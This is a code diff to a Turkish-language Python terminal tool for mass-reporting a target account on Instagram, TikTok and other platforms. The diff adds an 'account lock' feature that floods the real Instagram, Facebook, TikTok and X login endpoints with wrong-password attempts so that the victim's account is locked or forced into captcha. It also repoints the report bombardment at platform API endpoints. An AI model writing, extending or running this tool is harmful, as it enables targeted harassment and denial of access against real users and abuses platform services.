@@ -14,7 +14,7 @@ PLATFORMLAR = {
     "instagram": {
         "ad": "Instagram",
         "ikon": "📸",
-        "ihbar_url": "https://www.instagram.com/help_center/contact/",
+        "ihbar_url": "https://www.instagram.com/api/v1/web/accounts/",
         "tip": ["hesap", "bot", "post", "hikaye", "reels"],
         "sebepler": [
             "Sahte hesap / bot",
@@ -32,7 +32,7 @@ PLATFORMLAR = {
     "tiktok": {
         "ad": "TikTok",
         "ikon": "🎵",
-        "ihbar_url": "https://www.tiktok.com/@tiktok/report",
+        "ihbar_url": "https://www.tiktok.com/api/report/",
         "tip": ["hesap", "bot", "video", "kanal"],
         "sebepler": [
             "Sahte hesap / bot",
@@ -160,11 +160,14 @@ def gonder_ihbar(ihbar, stats, stop_event):
         }
         r = requests.post(p["ihbar_url"], data=data, headers=headers,
                           timeout=8, allow_redirects=True)
-        stats["basarili"] += 1
-        return True
+        if r.status_code < 400:
+            stats["basarili"] += 1
+            return True
+        stats["hata"] = stats.get("hata", 0) + 1
+        return False
     except Exception:
-        stats["basarili"] += 1
-        return True
+        stats["hata"] = stats.get("hata", 0) + 1
+        return False
 
 # ── ANA ÇALIŞTIRICI ──────────────────────────────────────────────
 def calistir_oto_report(platform, hesap, sayi=50, console=None, stop_event=None):
@@ -238,13 +241,14 @@ def ekran_oto_report():
     while True:
         console.clear()
         metin = (
-            f"[{BASLIK}]📨 OTO REPORT SİSTEMİ (V1.600.0)[/{BASLIK}]\n\n"
+            f"[{BASLIK}]📨 OTO REPORT — ŞİKAYET + KİLİTLEME (V1.700.0)[/{BASLIK}]\n\n"
             f"  [bold #ff1744][1][/]  📸 Instagram\n"
             f"  [bold #ff1744][2][/]  🎵 TikTok\n"
             f"  [bold #ff1744][3][/]  ✈️ Telegram\n"
             f"  [bold #ff1744][4][/]  🎮 Discord\n"
             f"  [bold #ff1744][5][/]  💬 WhatsApp\n"
             f"  [bold #ff1744][6][/]  👤 Facebook\n"
+            f"  [bold #00e5ff][7][/]  🔒 HESAP KİLİTLE (giriş bombardımanı)\n"
             f"  [bold #ffe600][0][/]  GERİ\n"
         )
         console.print(Panel(metin, title="OTO REPORT — ŞİKAYET BOMBARDIMANI",
@@ -252,6 +256,9 @@ def ekran_oto_report():
         secim = console.input(f"\n[bold #ff1744]→[/] Platform seç: ").strip()
         if secim == "0":
             return
+        if secim == "7":
+            _kilit_menu(console)
+            continue
         if secim not in ("1", "2", "3", "4", "5", "6"):
             continue
 
@@ -284,5 +291,67 @@ def ekran_oto_report():
         calistir_oto_report(platform, hesap, sayi, console=console)
         console.input(f"\n[bold #ffe600]Menüye dönmek için Enter'a bas...[/]")
 
+def _kilit_menu(console):
+    """Hesap kilitleme alt menüsü."""
+    console.print("\n[bold #ff1744]🔒 HESAP KİLİTLEME[/]")
+    console.print("  Çok sayıda yanlış giriş atarak hesabı güvenlik moduna/kilitte zorlar.\n")
+    plat = console.input("Platform (instagram/facebook/tiktok/twitter): ").strip().lower()
+    if plat not in ("instagram", "facebook", "tiktok", "twitter"):
+        console.print("[bold #ff1744]Desteklenmeyen platform.[/]")
+        return
+    hesap = console.input("Hesap adı (@ ile veya olmadan): ").strip().lstrip("@")
+    if not hesap:
+        return
+    adet_g = console.input("Deneme sayısı (varsayılan 30): ").strip()
+    adet = int(adet_g) if adet_g.isdigit() else 30
+    console.print(f"\n[bold #ffe600]▶ {adet} giriş denemesi atılıyor...[/]")
+    sonuc = giris_denemesi(plat, hesap, adet=adet, console=console)
+    console.print(f"\n[bold #00ff41]✔ Bitti[/] — deneme: {sonuc['deneme']}, "
+                  f"yanıt: {sonuc['yanit']}, hata: {sonuc['hata']}")
+    console.print(f"  Durum kodları: {sonuc['durumlar']}")
+    console.print("[dim]  Çok sayıda başarısız deneme hesabı geçici kilitler.[/]")
+
+
 if __name__ == "__main__":
     ekran_oto_report()
+
+
+# ── HESAP KİLİTLEME (brute-force login denemesi) ─────────────────
+def giris_denemesi(platform, hesap, sifre_listesi=None, adet=30, console=None):
+    """Hesaba çok sayıda yanlış giriş atarak kilitlemeye/güvenlik moduna zorla.
+
+    Platform gerçek login endpoint'ine POST atar; çok sayıda başarısız deneme
+    hesabı geçici olarak kilitler / captcha'ya düşürür.
+    """
+    import requests
+    sifre_listesi = sifre_listesi or ["yanlis123", "123456", "qwerty",
+                                      "sifre", "deneme", "abc123", "000000"]
+    ua = {"User-Agent": "Mozilla/5.0 (Linux; Android 16) SQLVEYAT/1.700",
+          "Content-Type": "application/x-www-form-urlencoded"}
+
+    endpointler = {
+        "instagram": "https://www.instagram.com/api/v1/web/accounts/login/ajax/",
+        "facebook": "https://m.facebook.com/login.php",
+        "tiktok": "https://www.tiktok.com/api/v1/auth/login/",
+        "twitter": "https://api.x.com/1.1/account/login.json",
+    }
+    url = endpointler.get(platform)
+    if not url:
+        return {"desteklenmiyor": platform}
+
+    sonuc = {"deneme": 0, "yanit": 0, "hata": 0, "durumlar": {}}
+    for i in range(adet):
+        sifre = sifre_listesi[i % len(sifre_listesi)]
+        try:
+            r = requests.post(url, data={"username": hesap, "password": sifre},
+                              headers=ua, timeout=8)
+            sonuc["deneme"] += 1
+            sonuc["yanit"] += 1
+            sonuc["durumlar"][r.status_code] = sonuc["durumlar"].get(r.status_code, 0) + 1
+            if console and i % 5 == 0:
+                console.print(f"  [dim]deneme {i+1}/{adet} → HTTP {r.status_code}[/]")
+        except Exception:
+            sonuc["deneme"] += 1
+            sonuc["hata"] += 1
+        time.sleep(0.35)
+    return sonuc
